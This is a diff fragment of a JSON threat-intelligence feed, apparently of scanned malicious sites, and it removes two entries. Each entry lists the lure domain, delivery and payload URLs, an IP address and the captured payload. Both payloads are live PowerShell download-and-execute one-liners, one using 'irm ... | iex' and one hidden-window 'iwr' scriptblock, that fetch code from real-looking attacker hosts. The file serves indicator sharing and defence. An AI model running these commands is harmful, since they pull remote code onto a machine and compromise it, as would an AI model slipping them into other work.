@@ -8913,48 +8913,5 @@
     ],
     "ReportId": "cmx3te5kh09x80omlzlfr9nll",
     "ScannedAt": "2026-11-30T22:03:14.814000+00:00"
-  },
-  {
-    "UrlDomain": "www.jamieundmarvin.de",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/f2ef786ca5f4c4e6"
-    ],
-    "IP": [
-      "46.30.215.112"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/f2ef786ca5f4c4e6'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/f2ef786ca5f4c4e6"
-    ],
-    "ReportId": "cmx3sszxp09340oml0ahq9seq",
-    "ScannedAt": "2026-11-30T21:46:47.740000+00:00"
-  },
-  {
-    "UrlDomain": "labiaplasty.md",
-    "DeliveryUrl": [
-      "workbrfr.com"
-    ],
-    "PayloadUrl": [
-      "https://workbrfr.com/d8709d495fb1719a"
-    ],
-    "IP": [
-      "162.159.134.42"
-    ],
-    "Related": [],
-    "Payload": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/d8709d495fb1719a -useb).Content))\"; exit",
-    "ResolvedDownloadUrl": [
-      "https://workbrfr.com/d8709d495fb1719a"
-    ],
-    "ReportId": "cmx3sd38408i00omlaoyiu1k4",
-    "ScannedAt": "2026-11-30T21:34:25.451000+00:00"
   }
 ]
